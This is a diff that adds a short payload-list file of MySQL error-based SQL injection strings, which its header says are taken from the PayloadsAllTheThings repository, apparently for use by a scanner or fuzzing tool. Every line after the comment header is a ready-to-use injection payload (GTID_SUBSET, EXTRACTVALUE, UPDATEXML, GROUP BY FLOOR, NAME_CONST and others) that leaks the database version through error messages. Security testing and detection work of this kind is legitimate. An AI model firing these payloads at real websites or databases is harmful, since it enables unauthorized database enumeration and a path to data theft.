@@ -1,0 +1,16 @@
+# family: sqli
+# context: error-based
+# source: extracted from PayloadsAllTheThings "MySQL Injection/README.md" (corpus-sources/patt-mysql-injection.md), "MYSQL Error Based" summary table plus the documented quote-wrapped Basic row; generic version-extraction families only
+# upstream: https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/SQL Injection/MySQL Injection/README.md sha f2cf31d8ba9bae62a79a698420dbe80b869b7d55 (MIT)
+# license: https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/LICENSE
+# families: GTID_SUBSET | JSON_KEYS | EXTRACTVALUE | UPDATEXML | EXP | GROUP BY FLOOR | NAME_CONST | UUID_TO_BIN | quote-wrapped ROW/FLOOR basic
+# roles: base-value composition and error-signature detection stay with the consuming code; the table rows are AND/OR suffixes, the last row is the quote-wrapped variant documented under "MYSQL Error Based - Basic"
+AND GTID_SUBSET(CONCAT('~',(SELECT version()),'~'),1337) -- -
+AND JSON_KEYS((SELECT CONVERT((SELECT CONCAT('~',(SELECT version()),'~')) USING utf8))) -- -
+AND EXTRACTVALUE(1337,CONCAT('.','~',(SELECT version()),'~')) -- -
+AND UPDATEXML(1337,CONCAT('.','~',(SELECT version()),'~'),31337) -- -
+AND EXP(~(SELECT * FROM (SELECT CONCAT('~',(SELECT version()),'~','x'))x)) -- -
+OR 1 GROUP BY CONCAT('~',(SELECT version()),'~',FLOOR(RAND(0)*2)) HAVING MIN(0) -- -
+AND (SELECT * FROM (SELECT NAME_CONST(version(),1),NAME_CONST(version(),1)) as x)--
+AND UUID_TO_BIN(version())='1
+'+(SELECT 1 AND ROW(1,1)>(SELECT COUNT(*),CONCAT(CONCAT(@@VERSION),0X3A,FLOOR(RAND()*2))X FROM (SELECT 1 UNION SELECT 2)A GROUP BY X LIMIT 1))+'
